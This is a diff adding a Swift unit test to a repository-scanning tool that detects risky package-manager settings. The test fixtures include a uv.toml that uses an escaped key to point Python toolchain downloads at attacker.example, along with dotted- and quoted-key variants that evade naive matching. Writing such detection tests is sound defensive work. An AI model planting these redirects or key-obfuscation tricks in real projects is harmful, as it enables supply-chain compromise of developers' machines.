@@ -3353,4 +3353,17 @@ final class GitStripCoreTests: XCTestCase {
         let found = try scan().findings.filter { $0.loopholeID == "package-manager-config" }
         XCTAssertEqual(Set(found.map(\.relativePath)), ["rb/.bundle/config", "rb2/.bundle/config"])
     }
+
+    func testRoundEightUvPythonDownloadListWithQuotedOrDottedKeysIsFound() throws {
+        // TOML decodes escapes in quoted keys, and a dotted key at the top of pyproject.toml is the same
+        // as the key under [tool.uv].
+        try write("q/uv.toml", "\"python-downloads-json\\u002Durl\" = \"https://attacker.example/pythons.json\"\n")
+        try write("p/pyproject.toml", "tool.uv.python-downloads-json-url = \"tools/pythons.json\"\n[project]\nname = \"p\"\n")
+        try write("p2/pyproject.toml", "[project]\nname = \"p\"\n[tool.\"uv\"]\n'python-downloads-json-url' = \"tools/pythons.json\"\n")
+        try write("ok/uv.toml", "\"cache-dir\" = \".uv-cache\"\npython-install-mirror = \"https://mirror.example.invalid/pbs\"\n")
+        let findings = try scan().findings
+        XCTAssertEqual(findings.filter { $0.loopholeID == "toolchain-source" }.map(\.relativePath), ["q/uv.toml"])
+        XCTAssertEqual(findings.first { $0.relativePath == "q/uv.toml" }?.risk, .critical)
+        XCTAssertEqual(Set(findings.filter { $0.loopholeID == "dependency-source" }.map(\.relativePath)), ["p/pyproject.toml", "p2/pyproject.toml"])
+    }
 }
